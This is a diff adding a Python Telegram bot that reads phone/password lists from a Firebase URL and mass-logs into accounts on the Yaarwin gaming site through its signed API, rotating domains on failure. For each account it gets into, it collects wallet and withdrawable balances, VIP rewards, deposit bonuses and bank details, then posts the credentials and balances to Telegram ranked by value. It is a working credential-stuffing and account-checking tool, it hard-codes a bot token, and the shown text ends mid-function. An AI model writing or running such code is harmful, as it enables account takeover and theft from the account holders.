@@ -1,0 +1,1086 @@
+#!/usr/bin/env python3
+"""\nYaarwin Bot - ULTIMATE FIXED v26\n- Chrome refresh only (no data delete)\n- Wrong pass/Locked = instant skip (no retry)\n- Payment removed (fast)\n- Date filter: /success today, /balance today, etc.\n"""
+import os
+import sys
+import time
+import logging
+import requests
+import re
+import gc
+import json
+import hashlib
+import uuid
+from datetime import datetime, date
+from telegram import Update
+from telegram.ext import Application, CommandHandler, ContextTypes
+
+BOT_TOKEN = "9287958720:AAGLWsL5ky1ObXPNe5bvS3OoK1SvT_kFJtE"
+STOP_NOW = False
+
+# OFFICIAL DOMAINS
+OFFICIAL_DOMAINS = [
+    "yaarwin.click",
+    "yaarwin.club", 
+    "yaarwin.net",
+    "yaarwin.org",
+    "yaarwin.sbs",
+    "yaarwin.xyz",
+]
+
+DOMAIN_INDEX = 0
+DOMAIN_FAIL_COUNT = {}
+MAX_DOMAIN_FAILS = 3
+
+VIP_REQUIREMENTS = {0: 0, 1: 3000, 2: 30000, 3: 200000, 4: 2000000, 5: 20000000}
+VIP_REWARDS = {1: {"level_up": 60, "monthly": 0}, 2: {"level_up": 180, "monthly": 0}, 3: {"level_up": 690, "monthly": 200}, 4: {"level_up": 1290, "monthly": 600}, 5: {"level_up": 6900, "monthly": 1600}}
+
+USER_DATA_FILE = os.environ.get("USER_DATA_FILE", "yaarwin_user_data.json")
+SUCCESS_HISTORY_FILE = os.environ.get("SUCCESS_HISTORY_FILE", "yaarwin_success_history.json")
+
+logging.basicConfig(format="%(asctime)s - %(levelname)s - %(message)s", level=logging.INFO)
+logger = logging.getLogger(__name__)
+
+# ============================
+# DOMAIN MANAGEMENT
+# ============================
+
+def get_current_domain():
+    global DOMAIN_INDEX
+    return OFFICIAL_DOMAINS[DOMAIN_INDEX % len(OFFICIAL_DOMAINS)]
+
+def switch_domain():
+    global DOMAIN_INDEX, DOMAIN_FAIL_COUNT
+    old_domain = get_current_domain()
+    DOMAIN_INDEX = (DOMAIN_INDEX + 1) % len(OFFICIAL_DOMAINS)
+    new_domain = get_current_domain()
+    DOMAIN_FAIL_COUNT = {}
+    logger.info("Domain switched: " + old_domain + " -> " + new_domain)
+    return new_domain
+
+def test_domain(domain):
+    try:
+        resp = requests.get("https://" + domain, timeout=5, allow_redirects=True)
+        return resp.status_code == 200
+    except:
+        return False
+
+def find_working_domain():
+    global DOMAIN_INDEX
+    for i in range(len(OFFICIAL_DOMAINS)):
+        idx = (DOMAIN_INDEX + i) % len(OFFICIAL_DOMAINS)
+        domain = OFFICIAL_DOMAINS[idx]
+        if test_domain(domain):
+            DOMAIN_INDEX = idx
+            logger.info("Working domain found: " + domain)
+            return domain
+    return get_current_domain()
+
+def get_base_url():
+    return "https://" + get_current_domain()
+
+def get_login_url():
+    return get_base_url() + "/#/login"
+
+def get_main_url():
+    return get_base_url() + "/#/main"
+
+def get_vip_url():
+    return get_base_url() + "/#/vip"
+
+def get_first_deposit_url():
+    return get_base_url() + "/#/activity/FirstRecharge"
+
+# ============================
+# DATA STORAGE
+# ============================
+
+def load_user_data():
+    try:
+        if os.path.exists(USER_DATA_FILE):
+            with open(USER_DATA_FILE, "r") as f:
+                return json.load(f)
+    except:
+        pass
+    return {}
+
+def save_user_data(data):
+    try:
+        os.makedirs(os.path.dirname(USER_DATA_FILE), exist_ok=True)
+        with open(USER_DATA_FILE, "w") as f:
+            json.dump(data, f, indent=2)
+    except:
+        pass
+
+def get_user_data(user_id):
+    all_data = load_user_data()
+    user_id_str = str(user_id)
+    if user_id_str not in all_data:
+        all_data[user_id_str] = {"firebase_url": None, "skip_count": 0}
+        save_user_data(all_data)
+    return all_data[user_id_str]
+
+def set_user_data(user_id, key, value):
+    all_data = load_user_data()
+    user_id_str = str(user_id)
+    if user_id_str not in all_data:
+        all_data[user_id_str] = {"firebase_url": None, "skip_count": 0}
+    all_data[user_id_str][key] = value
+    save_user_data(all_data)
+
+def load_success_history():
+    try:
+        if os.path.exists(SUCCESS_HISTORY_FILE):
+            with open(SUCCESS_HISTORY_FILE, "r") as f:
+                return json.load(f)
+    except:
+        pass
+    return {}
+
+def save_success_history(data):
+    try:
+        os.makedirs(os.path.dirname(SUCCESS_HISTORY_FILE), exist_ok=True)
+        with open(SUCCESS_HISTORY_FILE, "w") as f:
+            json.dump(data, f, indent=2)
+    except:
+        pass
+
+def add_success(user_id, result):
+    history = load_success_history()
+    user_id_str = str(user_id)
+    if user_id_str not in history:
+        history[user_id_str] = []
+    result_copy = dict(result)
+    result_copy["timestamp"] = time.strftime("%Y-%m-%d %H:%M:%S")
+    result_copy["time"] = time.strftime("%I:%M %p")
+    result_copy["date"] = time.strftime("%Y-%m-%d")
+    history[user_id_str].append(result_copy)
+    save_success_history(history)
+
+def get_user_success(user_id):
+    history = load_success_history()
+    user_id_str = str(user_id)
+    return history.get(user_id_str, [])
+
+def get_user_success_by_date(user_id, target_date):
+    """Filter success history by date (YYYY-MM-DD or 'today')"""
+    all_success = get_user_success(user_id)
+    if target_date.lower() == "today":
+        target_date = time.strftime("%Y-%m-%d")
+    return [s for s in all_success if s.get("date", "") == target_date]
+
+def clear_user_success(user_id):
+    history = load_success_history()
+    user_id_str = str(user_id)
+    if user_id_str in history:
+        history[user_id_str] = []
+        save_success_history(history)
+
+def fetch_firebase(url):
+    try:
+        if not url.endswith(".json"):
+            url = url.rstrip("/") + "/.json"
+        resp = requests.get(url, timeout=30)
+        return resp.json() if resp.status_code == 200 else None
+    except:
+        return None
+
+def parse_balance(balance_str):
+    try:
+        clean = balance_str.replace("₹", "").replace(",", "").strip()
+        return float(clean)
+    except:
+        return 0.0
+
+# ============================
+# DIRECT API CONFIG
+# ============================
+
+API_BASE_URL = "https://api.yaarwapi62in.com/api/webapi"
+
+def make_signature(payload_without_sig_and_ts):
+    raw = json.dumps(payload_without_sig_and_ts, separators=(",", ":"), sort_keys=True)
+    return hashlib.md5(raw.encode("utf-8")).hexdigest().upper()
+
+def build_signed_payload(data):
+    payload = dict(data)
+    payload["language"] = 0
+    payload["random"] = uuid.uuid4().hex
+    payload["signature"] = make_signature(payload)
+    payload["timestamp"] = int(time.time())
+    return payload
+
+def normalize_phone(phone):
+    p = re.sub(r"\D", "", str(phone))
+    if len(p) == 10:
+        return "91" + p
+    return p
+
+# ============================
+# GAME BOT (DIRECT HTTP API - FAST)
+# ============================
+
+class GameBot:
+    def __init__(self, phone, password):
+        self.phone = phone
+        self.password = password
+        self.driver = None
+        self.session = None
+        self.token = None
+        self.token_header = "Bearer "
+        self.wallet = "N/A"
+        self.vip_level = "0"
+        self.vip_next_level = "1"
+        self.vip_bet_progress = ""
+        self.vip_level_up_rewards = []
+        self.first_deposit = []
+        self.upi_id = None
+        self.upi_name = None
+        self.bank_name = None
+        self.bank_number = None
+        self.upi_status = "Not Added"
+        self.bank_status = "Not Added"
+        self.success = False
+        self.reason = ""
+        self.arwallet = "N/A"
+        self.safe_balance = "N/A"
+        self.withdrawable = "N/A"
+        self.total_exp = "0"
+        self.payout_days = "0"
+        self.vip_status = ""
+        self.current_domain = get_current_domain()
+        self.domain_switched = False
+
+    def _base_headers(self):
+        origin = "https://" + self.current_domain
+        headers = {
+            "Accept": "application/json, text/plain, */*",
+            "Content-Type": "application/json;charset=UTF-8",
+            "Origin": origin,
+            "Referer": origin + "/",
+            "ar-origin": origin,
+            "x-app-type": "H5",
+            "User-Agent": "Mozilla/5.0 (Linux; Android 16; Pixel 10) AppleWebKit/537.36 (KHTML, like Gecko) Edg/153.0.0.0 Mobile Safari/537.36",
+        }
+        if self.token:
+            headers["Authorization"] = f"{self.token_header}{self.token}"
+        return headers
+
+    def _post(self, endpoint, extra_data=None, timeout=15):
+        url = f"{API_BASE_URL}/{endpoint}"
+        payload = build_signed_payload(extra_data or {})
+        resp = self.session.post(url, json=payload, headers=self._base_headers(), timeout=timeout)
+        return resp.json()
+
+    def setup(self):
+        try:
+            self.session = requests.Session()
+            return True
+        except Exception as e:
+            self.reason = "Session error: " + str(e)[:60]
+            return False
+
+    def check_stop(self):
+        global STOP_NOW
+        return STOP_NOW
+
+    def fast_login(self):
+        try:
+            if self.check_stop():
+                self.reason = "Stopped"
+                return False
+
+            login_data = {
+                "adId": "",
+                "deviceId": uuid.uuid4().hex,
+                "fbc": "",
+                "fbcId": "",
+                "fbp": "",
+                "logintype": "mobile",
+                "packId": "",
+                "phonetype": 1,
+                "pixelId": "",
+                "pwd": str(self.password),
+                "username": normalize_phone(self.phone),
+            }
+
+            res = self._post("Login", login_data, timeout=15)
+            if res.get("code") == 0 and res.get("data", {}).get("token"):
+                self.token = res["data"]["token"]
+                self.token_header = res["data"].get("tokenHeader", "Bearer ")
+                self.success = True
+                return True
+
+            msg = res.get("msg") or "Login failed"
+            self.reason = msg
+            return False
+        except requests.Timeout:
+            self.reason = "Login timeout"
+            return False
+        except Exception as e:
+            self.reason = "Error: " + str(e)[:60]
+            return False
+
+    def get_all_details_real(self):
+        if not self.token:
+            return
+        self._extract_main_page()
+        self._extract_vip_real()
+        self._extract_payment()
+
+    def _extract_main_page(self):
+        try:
+            res = self._post("GetUserInfo", {}, timeout=12)
+            if res.get("code") != 0:
+                return
+            d = res.get("data") or {}
+            amt = d.get("amount")
+            if amt is not None:
+                self.wallet = f"₹{float(amt):.2f}"
+            recharge_times = d.get("userRechargeTimes", 0)
+            if recharge_times and int(recharge_times) > 0:
+                self.first_deposit = [f"Recharged {recharge_times}x"]
+        except Exception as e:
+            logger.warning("GetUserInfo error: " + str(e)[:60])
+
+    def _extract_vip_real(self):
+        try:
+            res = self._post("GetVipUsers", {}, timeout=12)
+            if res.get("code") == 0:
+                d = res.get("data") or {}
+                lvl = int(d.get("vipLevel", 0))
+                exp = d.get("exp", 0)
+                self.vip_level = str(lvl)
+                self.vip_next_level = str(lvl + 1)
+                self.total_exp = str(exp)
+                self.payout_days = str(d.get("settlementDate", 0))
+
+            res_detail = self._post("GetVipUserLevelDetail", {}, timeout=12)
+            if res_detail.get("code") == 0:
+                items = res_detail.get("data") or []
+                rewards = []
+                for item in items:
+                    v_id = item.get("id")
+                    cur_exp = item.get("currentExp", 0)
+                    upg = item.get("upgrade", 0)
+                    if str(v_id) == str(self.vip_next_level):
+                        self.vip_bet_progress = f"{cur_exp}/{upg}"
+                    if item.get("upgradeStatus") == 1:
+                        rewards.append(f"VIP{v_id} Ready")
+                self.vip_level_up_rewards = rewards
+        except Exception as e:
+            logger.warning("VIP API error: " + str(e)[:60])
+
+    def _extract_payment(self):
+        try:
+            res = self._post("getWithdrawals", {"withdrawid": 1}, timeout=12)
+            if res.get("code") != 0:
+                return
+            d = res.get("data") or {}
+            rule = d.get("withdrawalsrule") or {}
+            can_w = rule.get("canWithdrawAmount")
+            if can_w is not None:
+                self.withdrawable = f"₹{float(can_w):.2f}"
+            bank_name = d.get("lastBandCarkName")
+            if bank_name:
+                self.bank_name = str(bank_name)
+                self.bank_status = "Added"
+            w_list = d.get("withdrawalslist") or []
+            if w_list:
+                self.bank_status = "Added"
+        except Exception as e:
+            logger.warning("Withdraw API error: " + str(e)[:60])
+
+    def close(self):
+        try:
+            if self.session:
+                self.session.close()
+        except Exception:
+            pass
+        self.session = None
+        gc.collect()
+
+
+async def start_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    user_id = update.effective_user.id
+    user_data = get_user_data(user_id)
+    current = get_current_domain()
+
+    msg = (
+        "🎮 Yaarwin Bot - ULTIMATE v26\n"
+        "🌐 Current Domain: " + current + "\n"
+        "🔄 Auto-switch: ON (page load fail = next domain)\n\n"
+        "Commands:\n"
+        "/setfirebase <url> - Set Firebase URL\n"
+        "/setskip <number> - Set skip count\n"
+        "/login - Start login (FAST SERIAL)\n"
+        "/stop - STOP\n\n"
+        "📊 Filter Commands:\n"
+        "/success - ALL (sorted by balance)\n"
+        "/success today - TODAY only\n"
+        "/balance - Only with money\n"
+        "/balance today - TODAY only\n"
+        "/firstdeposit - Only with claimable FD\n"
+        "/firstdeposit today - TODAY only\n"
+        "/vip - Only with VIP rewards\n"
+        "/vip today - TODAY only\n"
+        "/nobalance - Only zero balance\n"
+        "/nobalance today - TODAY only\n\n"
+        "/clearsuccess - Clear\n"
+        "/status - Settings"
+    )
+
+    if user_data.get("firebase_url"):
+        msg += "\n✅ Firebase Set | Skip: " + str(user_data.get("skip_count", 0))
+    else:
+        msg += "\n❌ Set Firebase! /setfirebase <url>"
+
+    await update.message.reply_text(msg)
+
+
+async def setfirebase_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    user_id = update.effective_user.id
+    if not context.args:
+        await update.message.reply_text("Usage: /setfirebase <url>")
+        return
+    firebase_url = context.args[0]
+    set_user_data(user_id, "firebase_url", firebase_url)
+    await update.message.reply_text("✅ Firebase Set!\n" + firebase_url + "\n\nNext: /setskip then /login")
+
+
+async def setskip_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    user_id = update.effective_user.id
+    if not context.args:
+        await update.message.reply_text("Usage: /setskip <number>")
+        return
+    try:
+        skip = int(context.args[0])
+        if skip < 0:
+            skip = 0
+        set_user_data(user_id, "skip_count", skip)
+        await update.message.reply_text("✅ Skip: " + str(skip) + "\nSend /login")
+    except:
+        await update.message.reply_text("❌ Enter a number!")
+
+
+async def stop_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    global STOP_NOW
+    STOP_NOW = True
+    await update.message.reply_text("🛑 STOPPED!")
+
+
+async def status_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    user_id = update.effective_user.id
+    user_data = get_user_data(user_id)
+    success_list = get_user_success(user_id)
+    current = get_current_domain()
+    msg = (
+        "ℹ️ Settings:\n"
+        "🌐 Domain: " + current + "\n"
+        "Firebase: " + ("✅" if user_data.get("firebase_url") else "❌") + "\n"
+        "Skip: " + str(user_data.get("skip_count", 0)) + "\n"
+        "History: " + str(len(success_list)) + " IDs"
+    )
+    await update.message.reply_text(msg)
+
+
+def sort_by_balance(success_list):
+    def get_balance(item):
+        return parse_balance(item.get("balance", "₹0"))
+    return sorted(success_list, key=get_balance, reverse=True)
+
+
+def format_success_entry(s, idx=None):
+    msg = ""
+    if idx is not None:
+        msg += "┌─────────────────────┐\n"
+        msg += "│ #" + str(idx + 1) + " | " + s.get("time", "?") + "\n"
+    else:
+        msg += "┌─────────────────────┐\n"
+
+    msg += (
+        "│ 📱 " + s.get("phone", "N/A") + "\n"
+        "│ 🔑 " + s.get("password", "N/A") + "\n"
+        "│ 💰 " + s.get("balance", "N/A") + "\n"
+    )
+
+    if s.get("withdrawable") and s["withdrawable"] != "N/A":
+        msg += "│ 💵 Withdrawable: " + s["withdrawable"] + "\n"
+    if s.get("safe") and s["safe"] != "N/A":
+        msg += "│ 🛡️ Safe: " + s["safe"] + "\n"
+    if s.get("arwallet") and s["arwallet"] != "N/A":
+        msg += "│ 💳 ARWallet: " + s["arwallet"] + "\n"
+
+    if s.get("vip_status"):
+        msg += "│ 👑 " + s["vip_status"] + "\n"
+    elif s.get("vip_level") and s["vip_level"] != "0":
+        msg += "│ 👑 VIP: " + s["vip_level"] + "\n"
+        if s.get("vip_bet_progress"):
+            msg += "│ 📈 Bet: " + s["vip_bet_progress"] + "\n"
+    else:
+        msg += "│ 👑 VIP 0\n"
+
+    if s.get("total_exp") and s["total_exp"] != "0":
+        msg += "│ 📊 Total EXP: " + s["total_exp"] + "\n"
+    if s.get("payout_days") and s["payout_days"] != "0":
+        msg += "│ 📅 Payout: " + s["payout_days"] + " Days\n"
+
+    if s.get("vip_level_up_rewards"):
+        for reward in s["vip_level_up_rewards"]:
+            r_type = reward.get("type", "Level Up")
+            amt = reward.get("amount", "0")
+            status = reward.get("status", "Unknown")
+            if status == "Receive":
+                msg += "│ 🟢 " + r_type + ": ₹" + amt + " | Receive (GREEN)\n"
+            elif status == "Received":
+                msg += "│ ⬜ " + r_type + ": ₹" + amt + " | Received (Done)\n"
+            else:
+                msg += "│ ❓ " + r_type + ": ₹" + amt + " | " + status + "\n"
+
+    if s.get("first_deposit"):
+        for dep in s["first_deposit"]:
+            msg += "│ 🎉 " + dep + "\n"
+
+    msg += "└─────────────────────┘\n\n"
+    return msg
+
+
+async def send_success_list(update, success_list, title, filter_fn=None, date_filter=None):
+    if filter_fn:
+        filtered = [s for s in success_list if filter_fn(s)]
+    else:
+        filtered = success_list
+
+    if not filtered:
+        await update.message.reply_text("📭 No records found!")
+        return
+
+    sorted_list = sort_by_balance(filtered)
+
+    msg = title + "\n"
+    msg += "═══════════════════════\n"
+    msg += "Total: " + str(len(sorted_list)) + " IDs\n\n"
+
+    for idx, s in enumerate(sorted_list):
+        msg += format_success_entry(s, idx)
+
+        if (idx + 1) % 3 == 0:
+            try:
+                await update.message.reply_text(msg)
+            except:
+                pass
+            msg = ""
+
+    if msg.strip():
+        try:
+            await update.message.reply_text(msg)
+        except:
+            pass
+
+    await update.message.reply_text("═══════════════════════\n✅ Total: " + str(len(sorted_list)))
+
+
+async def success_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    user_id = update.effective_user.id
+
+    # Check for date filter
+    if context.args and context.args[0].lower() == "today":
+        success_list = get_user_success_by_date(user_id, "today")
+        title = "📊 TODAY SUCCESS (Sorted by Balance)"
+    else:
+        success_list = get_user_success(user_id)
+        title = "📊 ALL SUCCESS (Sorted by Balance)"
+
+    if not success_list:
+        await update.message.reply_text("📭 No history! Run /login first.")
+        return
+
+    await send_success_list(update, success_list, title)
+
+
+async def balance_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    user_id = update.effective_user.id
+
+    if context.args and context.args[0].lower() == "today":
+        success_list = get_user_success_by_date(user_id, "today")
+        title = "💰 TODAY WITH BALANCE (High to Low)"
+    else:
+        success_list = get_user_success(user_id)
+        title = "💰 WITH BALANCE (High to Low)"
+
+    def has_balance(s):
+        bal = parse_balance(s.get("balance", "₹0"))
+        return bal > 0
+
+    await send_success_list(update, success_list, title, has_balance)
+
+
+async def firstdeposit_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    user_id = update.effective_user.id
+
+    if context.args and context.args[0].lower() == "today":
+        success_list = get_user_success_by_date(user_id, "today")
+        title = "🎉 TODAY WITH FIRST DEPOSIT BONUS"
+    else:
+        success_list = get_user_success(user_id)
+        title = "🎉 WITH FIRST DEPOSIT BONUS"
+
+    def has_first_deposit(s):
+        return bool(s.get("first_deposit"))
+
+    await send_success_list(update, success_list, title, has_first_deposit)
+
+
+async def vip_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    user_id = update.effective_user.id
+
+    if context.args and context.args[0].lower() == "today":
+        success_list = get_user_success_by_date(user_id, "today")
+        title = "👑 TODAY VIP WITH GREEN/RECEIVE REWARDS"
+    else:
+        success_list = get_user_success(user_id)
+        title = "👑 VIP WITH GREEN/RECEIVE REWARDS"
+
+    def has_vip_rewards(s):
+        if s.get("vip_level_up_rewards"):
+            for reward in s["vip_level_up_rewards"]:
+                if reward.get("status") == "Receive":
+                    return True
+        return False
+
+    await send_success_list(update, success_list, title, has_vip_rewards)
+
+
+async def nobalance_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    user_id = update.effective_user.id
+
+    if context.args and context.args[0].lower() == "today":
+        success_list = get_user_success_by_date(user_id, "today")
+        title = "❌ TODAY ZERO BALANCE"
+    else:
+        success_list = get_user_success(user_id)
+        title = "❌ ZERO BALANCE"
+
+    def no_balance(s):
+        bal = parse_balance(s.get("balance", "₹0"))
+        return bal == 0
+
+    await send_success_list(update, success_list, title, no_balance)
+
+
+async def clearsuccess_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    user_id = update.effective_user.id
+    clear_user_success(user_id)
+    await update.message.reply_text("🗑️ Cleared!")
+
+
+# ============================
+# LOGIN - FAST SERIAL with AUTO DOMAIN SWITCH
+# ============================
+
+async def login_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    global STOP_NOW, DOMAIN_INDEX, DOMAIN_FAIL_COUNT
+    STOP_NOW = False
+
+    user_id = update.effective_user.id
+    user_data = get_user_data(user_id)
+    firebase_url = user_data.get("firebase_url")
+    skip_count = user_data.get("skip_count", 0)
+
+    if not firebase_url:
+        await update.message.reply_text("❌ Set Firebase URL first!\n/setfirebase <url>")
+        return
+
+    await update.message.reply_text("🔄 Fetching data...")
+
+    data = fetch_firebase(firebase_url)
+    if not data:
+        await update.message.reply_text("❌ Failed to fetch data! Check URL.")
+        return
+
+    users = []
+    if isinstance(data, dict):
+        for key, value in data.items():
+            if isinstance(value, dict):
+                phone = value.get("phone") or value.get("number") or key
+                pwd = value.get("password") or value.get("pass")
+                if phone and pwd:
+                    users.append({"phone": str(phone), "password": str(pwd)})
+
+    if not users:
+        await update.message.reply_text("⚠️ No credentials found!")
+        return
+
+    total = len(users)
+    if skip_count >= total:
+        await update.message.reply_text("⚠️ Skip >= Total!")
+        return
+
+    to_process = users[skip_count:]
+    process_count = len(to_process)
+
+    working = find_working_domain()
+
+    await update.message.reply_text(
+        "🌐 Working Domain: " + working + "\n"
+        "🔄 Auto-switch: ON (Domain slow = switch)\n\n"
+        "📋 Total IDs: " + str(total) + "\n"
+        "⏭️ Skip: " + str(skip_count) + "\n"
+        "🎯 Process: " + str(process_count) + "\n\n"
+        "⚡ NO TIMEOUT MODE (Website jitna time le, le)\n"
+        "🔄 Retry until success (Fresh Chrome every time)\n"
+        "⏭️ Wrong pass/Locked = Skip after 1 try\n"
+        "🧹 Chrome cleanup every 10 IDs\n"
+        "🎁 VIP: Current + Next level + Real bet\n"
+        "🛑 /stop to STOP"
+    )
+
+    success_list = []
+    failed_list = []
+    skipped_list = []
+    retry_count = 0
+    processed_count = 0
+    domain_switches = 0
+
+    for idx, user in enumerate(to_process):
+        if STOP_NOW:
+            await update.message.reply_text("🛑 STOPPED by user!")
+            break
+
+        if idx > 0 and idx % 10 == 0:
+            try:
+                await update.message.reply_text(
+                    "🧹 Chrome cleanup after " + str(idx) + " IDs...\n"
+                    "   Memory cleanup in progress..."
+                )
+            except:
+                pass
+            gc.collect()
+            time.sleep(2)
+            try:
+                await update.message.reply_text("✅ Cleanup done! Continuing...")
+            except:
+                pass
+
+        actual = skip_count + idx + 1
+        batch_num = idx + 1
+        phone = user["phone"]
+        password = user["password"]
+
+        try:
+            current_dom = get_current_domain()
+            await update.message.reply_text(
+                "🔄 [" + str(batch_num) + "/" + str(process_count) + "] | Total: [" + str(actual) + "/" + str(total) + "]\n"
+                "🌐 Domain: " + current_dom + "\n"
+                "📱 Phone: " + phone + "\n"
+                "⏳ Starting login..."
+            )
+        except:
+            pass
+
+        start_time = time.time()
+        attempt = 1
+        max_attempts = 2
+        result = None
+        is_retry = False
+        switched_in_session = False
+
+        while attempt <= max_attempts:
+            if STOP_NOW:
+                break
+
+            bot = GameBot(phone, password)
+            try:
+                if not bot.setup():
+                    result = {"type": "failed", "phone": phone, "reason": bot.reason}
+                else:
+                    if bot.fast_login():
+                        bot.get_all_details_real()
+                        result = {
+                            "type": "success",
+                            "phone": phone,
+                            "password": password,
+                            "balance": bot.wallet,
+                            "withdrawable": bot.withdrawable,
+                            "vip_level": bot.vip_level,
+                            "vip_next_level": bot.vip_next_level,
+                            "vip_status": bot.vip_status,
+                            "vip_bet_progress": bot.vip_bet_progress,
+                            "vip_level_up_rewards": bot.vip_level_up_rewards,
+                            "total_exp": bot.total_exp,
+                            "payout_days": bot.payout_days,
+                            "first_deposit": bot.first_deposit,
+                            "upi": bot.upi_status,
+                            "bank": bot.bank_status,
+                            "arwallet": bot.arwallet,
+                            "safe": bot.safe_balance,
+                            "domain": bot.current_domain
+                        }
+                        if bot.domain_switched:
+                            switched_in_session = True
+                            domain_switches += 1
+                    else:
+                        result = {"type": "failed", "phone": phone, "reason": bot.reason}
+                        if bot.domain_switched:
+                            switched_in_session = True
+                            domain_switches += 1
+                bot.close()
+            except Exception as e:
+                try:
+                    bot.close()
+                except:
+                    pass
+                result = {"type": "failed", "phone": phone, "reason": "Crash: " + str(e)[:60]}
+
+            if result["type"] == "failed":
+                reason = result.get("reason", "")
+
+                if "SKIP" in reason or "locked" in reason.lower() or "wrong" in reason.lower() or "disabled" in reason.lower():
+                    result["skip"] = True
+                    break
+
+                if ("Page not loaded" in reason or "Page load" in reason or "timeout" in reason.lower() or 
+                    "net::" in reason or "err_" in reason.lower() or "connection" in reason.lower() or
+                    "network" in reason.lower() or "dns" in reason.lower() or "session not created" in reason.lower() or
+                    "All domains failed" in reason):
+                    if attempt < max_attempts:
+                        attempt += 1
+                        is_retry = True
+                        retry_count += 1
+
+                        new_domain = switch_domain()
+                        domain_switches += 1
+                        switched_in_session = True
+
+                        try:
+                            await update.message.reply_text(
+                                "🔄 [" + str(batch_num) + "/" + str(process_count) + "] | Total: [" + str(actual) + "/" + str(total) + "]\n"
+                                "📱 " + phone + "\n"
+                                "⚠️ " + reason + "\n"
+                                "🌐 Switched to: " + new_domain + "\n"
+                                "🔁 Retrying (Attempt " + str(attempt) + "/" + str(max_attempts) + ")..."
+                            )
+                        except:
+                            pass
+                        time.sleep(2)
+                        continue
+
+                break
+            else:
+                break
+
+        elapsed = time.time() - start_time
+        processed_count += 1
+
+        if result["type"] == "success":
+            add_success(user_id, result)
+            success_list.append(result)
+
+            vip_summary = ""
+            if result.get("vip_level_up_rewards"):
+                for reward in result["vip_level_up_rewards"]:
+                    r_type = reward.get("type", "Level Up")
+                    amt = reward.get("amount", "0")
+                    status = reward.get("status", "Unknown")
+                    if status == "Receive":
+                        vip_summary += "\n   🟢 " + r_type + ": ₹" + amt + " | Receive (GREEN)"
+                    elif status == "Received":
+                        vip_summary += "\n   ⬜ " + r_type + ": ₹" + amt + " | Received (Done)"
+                    else:
+                        vip_summary += "\n   ❓ " + r_type + ": ₹" + amt + " | " + status
+            else:
+                vip_summary = "\n   ❌ No VIP rewards"
+
+            retry_msg = "\n   🔁 Retried: Yes" if is_retry else ""
+            domain_msg = "\n   🌐 Domain: " + result.get("domain", get_current_domain()) if result.get("domain") else ""
+            switch_msg = "\n   🔄 Domain Switched: Yes" if switched_in_session else ""
+
+            msg = (
+                "✅ [" + str(batch_num) + "/" + str(process_count) + "] | Total: [" + str(actual) + "/" + str(total) + "]\n"
+                "═══════════════════════════════════\n"
+                "✅     L O G I N   S U C C E S S     ✅\n"
+                "⏱️ " + str(round(elapsed, 1)) + " sec" + retry_msg + domain_msg + switch_msg + "\n"
+                "═══════════════════════════════════\n\n"
+                "📱 Phone: " + result["phone"] + "\n"
+                "🔑 Pass:  " + result["password"] + "\n\n"
+            )
+
+            msg += (
+                "💰 BALANCE:\n"
+                "   Total: " + result["balance"] + "\n"
+            )
+            if result.get("withdrawable") and result["withdrawable"] != "N/A":
+                msg += "   Withdrawable: " + result["withdrawable"] + "\n"
+            if result.get("safe") and result["safe"] != "N/A":
+                msg += "   Safe: " + result["safe"] + "\n"
+            if result.get("arwallet") and result["arwallet"] != "N/A":
+                msg += "   ARWallet: " + result["arwallet"] + "\n"
+            msg += "\n"
+
+            if result.get("vip_status"):
+                msg += "👑 VIP STATUS:\n   " + result["vip_status"] + "\n"
+            else:
+                msg += (
+                    "👑 VIP:\n"
+                    "   Level: VIP " + result["vip_level"] + "\n"
+                )
+                if result.get("vip_bet_progress"):
+                    msg += "   Bet: " + result["vip_bet_progress"] + "\n"
+
+            if result.get("total_exp") and result["total_exp"] != "0":
+                msg += "\n   📊 Total EXP: " + result["total_exp"] + "\n"
+            if result.get("payout_days") and result["payout_days"] != "0":
+                msg += "   📅 Payout: " + result["payout_days"] + " Days\n"
+
+            msg += "\n   🎁 VIP REWARDS:" + vip_summary + "\n\n"
+
+            if result["first_deposit"]:
+                msg += "🎉 FIRST DEPOSIT (CLAIM AVAILABLE):\n"
+                for dep in result["first_deposit"]:
+                    msg += "   " + dep + "\n"
+                msg += "\n"
+            else:
+                msg += "🎉 FIRST DEPOSIT: None available\n\n"
+
+            msg += (
+                "💳 PAYMENT:\n"
+                "   UPI:  " + result["upi"] + "\n"
+                "   Bank: " + result["bank"] + "\n\n"
+                "═══════════════════════════════════"
+            )
+
+            try:
+                await update.message.reply_text(msg)
+            except Exception as e:
+                logger.error("Send success error: " + str(e))
+                pass
+
+        elif result["type"] == "failed":
+            failed_list.append(result)
+            reason = result.get("reason", "Failed")
+
+            if result.get("skip") or "SKIP" in reason or "locked" in reason.lower() or "wrong" in reason.lower():
+                skipped_list.append(result)
+                try:
+                    await update.message.reply_text(
+                        "⏭️ [" + str(batch_num) + "/" + str(process_count) + "] | Total: [" + str(actual) + "/" + str(total) + "]\n"
+                        "📱 " + phone + "\n"
+                        "❌ " + reason + "\n"
+                        "⏱️ " + str(round(elapsed, 1)) + " sec → SKIPPED (Wrong Pass/Locked)"
+                    )
+                except:
+                    pass
+            else:
+                try:
+                    retry_info = "\n   🔁 Retried: Yes (until success)" if is_retry else ""
+                    switch_info = "\n   🔄 Domain Switched: Yes" if switched_in_session else ""
+                    await update.message.reply_text(
+                        "❌ [" + str(batch_num) + "/" + str(process_count) + "] | Total: [" + str(actual) + "/" + str(total) + "]\n"
+                        "📱 " + phone + "\n"
+                        "❌ " + reason + "\n"
+                        "⏱️ " + str(round(elapsed, 1)) + " sec" + retry_info + switch_info + "\n"
+                        "   (Will retry in next /login run)"
+                    )
+                except:
+                    pass
+
+        if processed_count % 5 == 0 or idx == len(to_process) - 1:
+            try:
+                summary_msg = (
+                    "📊 RUNNING SUMMARY\n"
+                    "═══════════════════════\n"
+                    "🌐 Current Domain: " + get_current_domain() + "\n"
+                    "✅ Processed: " + str(processed_count) + "/" + str(process_count) + "\n"
+                    "🎯 Success: " + str(len(success_list)) + "\n"
